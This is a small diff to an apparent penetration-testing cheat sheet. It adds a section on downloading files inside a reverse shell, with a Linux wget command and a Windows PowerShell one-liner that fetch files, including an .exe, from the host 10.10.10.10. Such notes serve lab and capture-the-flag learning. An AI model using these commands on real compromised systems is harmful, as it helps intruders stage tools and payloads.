@@ -16,3 +16,7 @@
 ## Search files
 * updatedb
 * locate xyz.txt
+
+## Download files
+* In reverse shell - Linux: wget 10.10.10.10/file
+* In reverse shell - Windows: `powershell -c "(new-object System.Net.WebClient).DownloadFile('http://10.10.10.10/file.exe','C:\Users\user\Desktop\file.exe')"`
